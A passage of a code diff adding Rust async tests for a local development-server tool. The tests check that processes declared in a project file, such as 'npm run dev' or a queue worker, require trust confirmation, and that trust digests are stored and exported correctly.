+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+        assert_eq!(
+            linked_entry(&state, "acme").await.unwrap().project_trust,
+            None
+        );
+    }
+
+    #[tokio::test]
+    async fn a_partly_matching_block_still_needs_confirmation() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let two = format!("{WITH_PROCESSES}\n[[processes]]\nname = \"queue\"\ncommand = \"php artisan queue:work\"\n");
+        let dir = project(tmp.path(), "acme", Some(&two));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let file = ProjectFile::from_toml(&two).unwrap();
+        let spec = crate::site_processes::spec_of(file.processes.first().unwrap());
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: spec,
+            },
+            &state,
+        )
+        .await);
+
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.get("queue").is_none());
+    }
+
+    #[tokio::test]
+    async fn a_parked_site_stores_its_trust_under_the_docroot() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let parent = tmp.path().join("Sites");
+        let dir = project(&parent, "shop", Some(WITH_PROCESSES));
+        ok(handle_mutation(Request::Park { path: parent }, &state).await);
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let (job, log, _) = apply_trusting(&state, &dir, digest.clone()).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let site = site_of(&state, "shop").await;
+        let key = site.document_root().to_string_lossy().into_owned();
+        let cfg = state.config.lock().await;
+        let entry = cfg.site_processes.parked.get(&key).unwrap();
+        assert_eq!(entry.project_trust, digest);
+        assert!(entry.set.get("vite").is_some());
+        assert!(cfg.site_processes.linked.is_empty());
+    }
+
+    #[tokio::test]
+    async fn export_keeps_the_files_processes() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", None);
+        link_site(&state, "acme", &dir).await;
+        std::fs::write(dir.join(PROJECT_FILE_NAME), WITH_PROCESSES).unwrap();
+        let (commands, digest, trusted) = trust_of(export("acme", &state).await);
+        assert_eq!(commands, vec!["npm run dev".to_owned()]);
+        assert!(digest.is_some());
+        assert!(!trusted);
+        let written = ProjectFile::load(&dir.join(PROJECT_FILE_NAME))
+            .unwrap()
+            .unwrap();
+        assert_eq!(written.idle_timeout, Some(30));
+        assert_eq!(written.processes.len(), 1);
     }
 }
